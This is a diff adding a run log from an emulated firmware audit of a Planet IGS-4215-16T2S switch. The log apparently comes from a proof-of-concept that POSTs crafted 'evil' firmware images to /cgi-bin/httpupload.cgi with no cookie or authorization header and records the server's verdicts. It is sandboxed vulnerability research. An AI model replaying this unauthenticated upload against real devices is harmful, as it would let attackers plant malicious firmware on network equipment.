@@ -1,0 +1,23 @@
++   1.3s firmware Boa command line: /bin/boa  -c /home/
++   1.3s initramfs: vendor CPIO 6206464 bytes + /lab,/sqfs,/modsqfs add-on 23269888 bytes -> malta.cpio.gz 13709941 bytes
++   1.3s qemu: qemu-system-mips -M malta -cpu 24Kf -accel tcg,thread=single -m 256M -smp 1 -display none -monitor none -serial stdio -no-reboot -kernel /home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Planet/IGS-4215-16T2S__B11-22/_work/malta.cpio.gz -append 'console=ttyS0,115200 rdinit=/lab/init rootfstype=ramfs loglevel=7 panic=1' -nic user,model=pcnet,restrict=on,net=192.168.1.0/24,host=192.168.1.2,hostfwd=tcp:127.0.0.1:40429-192.168.1.254:80 -pidfile /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Planet/IGS-4215-16T2S__B11-22/_work/malta.pid
++   1.3s qemu pid 2344167, http://127.0.0.1:40429 -> guest 192.168.1.254:80
++  28.8s GET / -> 200, 218 bytes, Server: Hydra/0.1.8
++  28.9s GET /cgi-bin/dispatcher.cgi?cmd=0 -> 200, 1405 bytes, Server: Hydra/0.1.8
++  29.4s guest command 'sh /lab/clean.sh' -> done
++  29.4s POST /cgi-bin/httpupload.cgi  file=evil_badcrc.bix (6657887 bytes, md5 60ebf4f2dbb52fe4324705eda04db926) - no cookie, no Authorization header
++  30.2s   -> HTTP 200, 503 bytes response in 0.8s, body says: 'Image CRC32 Error'
++  30.7s guest command 'sh /lab/state.sh 1_badcrc' -> done
++  53.2s guest command 'sh /lab/state.sh 1_badcrc_after' -> done
++  53.7s guest command 'sh /lab/clean.sh' -> done
++  53.7s POST /cgi-bin/httpupload.cgi  file=evil.bix (6657887 bytes, md5 425c2c1e9c52dc8a43db71a68cfa528f) - no cookie, no Authorization header
++  54.4s   -> HTTP 502, 131 bytes response in 0.7s, body says: '(no known verdict string)'
++  54.9s guest command 'sh /lab/state.sh 2_evil' -> done
++  77.4s guest command 'sh /lab/state.sh 2_evil_after' -> done
++  77.9s guest command 'sh /lab/clean.sh' -> done
++  77.9s POST /cgi-bin/httpupload.cgi  file=evil_badmagic.bix (6664874 bytes, md5 9d9102012062101c2b761d25aaa67e87) - no cookie, no Authorization header
++  78.7s   -> HTTP 200, 507 bytes response in 0.8s, body says: 'Image Signature Error'
++  79.2s guest command 'sh /lab/state.sh 3_badmagic' -> done
++ 101.7s guest command 'sh /lab/state.sh 3_badmagic_after' -> done
++ 101.7s PoC sequence finished
++ 101.7s QEMU exit 0, console 33618 bytes
